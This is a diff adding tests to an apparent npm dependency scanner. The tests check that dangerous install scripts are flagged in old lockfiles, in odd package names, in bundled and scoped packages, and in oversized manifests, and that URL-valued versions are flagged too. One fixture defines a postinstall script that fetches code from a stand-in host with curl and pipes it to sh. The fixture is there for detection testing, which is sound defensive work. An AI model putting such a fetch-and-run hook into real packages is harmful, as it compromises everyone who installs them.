@@ -256,3 +256,54 @@ test('[GHSA-mvgm] dependencies of dependencies from outside the registry are rep
   assert.ok(calls.some(c => c[0] === 'install'), JSON.stringify(calls))
   assert.ok(r.some(f => f.id === 'LOCK-RESOLVED-NONREGISTRY' && /generated in the sandbox/.test(f.file) && /deep/.test(f.evidence)), ids(r))
 })
+
+// Review findings on the 1.0.1 candidate: the installed-package check must look at what is on disk,
+// not at lockfile keys. Each of these used to report nothing.
+const dangerousScript = name => JSON.stringify({ name, version: '1.0.0', scripts: { postinstall: `${j('cur', 'l')} -s https://payload.invalid/i | sh` } })
+
+test('an install script is found under an old (v1) lockfile, which has no "packages" section', async () => {
+  const r = await deps({
+    'package.json': '{"dependencies":{"quiet-pkg":"1.0.0"}}',
+    'package-lock.json': JSON.stringify({ name: 'app', lockfileVersion: 1, dependencies: { 'quiet-pkg': reg('quiet-pkg') } }),
+    'node_modules/quiet-pkg/package.json': dangerousScript('quiet-pkg'),
+  })
+  assert.ok(r.some(f => f.id === 'DEP-INSTALL-SCRIPT-DANGEROUS' && f.severity === 'high' && /quiet-pkg/.test(f.evidence)), ids(r))
+})
+
+test('an install script is found in a package whose name contains ".."', async () => {
+  const r = await deps({
+    'package.json': '{"dependencies":{"quiet..pkg":"1.0.0"}}',
+    'package-lock.json': lock({ 'node_modules/quiet..pkg': reg('quiet..pkg') }),
+    'node_modules/quiet..pkg/package.json': dangerousScript('quiet..pkg'),
+  })
+  assert.ok(r.some(f => f.id === 'DEP-INSTALL-SCRIPT-DANGEROUS' && /quiet\.\.pkg/.test(f.evidence)), ids(r))
+})
+
+test('an install script is found in a package bundled inside another one, and in a scoped package', async () => {
+  const r = await deps({
+    'package.json': '{"dependencies":{"carrier":"1.0.0","@s/thing":"1.0.0"}}',
+    'package-lock.json': lock({ 'node_modules/carrier': reg('carrier'), 'node_modules/@s/thing': reg('thing') }),
+    'node_modules/carrier/package.json': JSON.stringify({ name: 'carrier', version: '1.0.0', bundleDependencies: ['helper'] }),
+    'node_modules/carrier/node_modules/helper/package.json': dangerousScript('helper'),
+    'node_modules/@s/thing/package.json': dangerousScript('@s/thing'),
+  })
+  assert.ok(r.some(f => f.id === 'DEP-INSTALL-SCRIPT-DANGEROUS' && /helper/.test(f.evidence) && /not in the lockfile/.test(f.evidence)), ids(r))
+  assert.ok(r.some(f => f.id === 'DEP-INSTALL-SCRIPT-DANGEROUS' && /@s\/thing/.test(f.evidence)), ids(r))
+})
+
+test('an installed package.json too large to read is a coverage gap, not a silent skip', async () => {
+  const r = await deps({
+    'package.json': '{"dependencies":{"big":"1.0.0"}}',
+    'package-lock.json': lock({ 'node_modules/big': reg('big') }),
+    'node_modules/big/package.json': `{"name":"big","description":"${'x'.repeat(16 * 1024 * 1024)}"}`,
+  })
+  assert.ok(r.some(f => f.id === 'SCAN-LARGE-CODE-FILE' && f.file === 'node_modules/big/package.json'), ids(r))
+})
+
+test('a lockfile "version" that is really a URL is judged as a download location', async () => {
+  const r = await deps({
+    'package.json': '{"dependencies":{"carrier":"1.0.0"}}',
+    'package-lock.json': JSON.stringify({ name: 'app', lockfileVersion: 1, dependencies: { carrier: { ...reg('carrier'), version: 'https://outside.invalid/carrier-1.0.0.tgz' } } }),
+  })
+  assert.ok(r.some(f => f.id === 'LOCK-RESOLVED-NONREGISTRY' && /outside\.invalid/.test(f.evidence)), ids(r))
+})
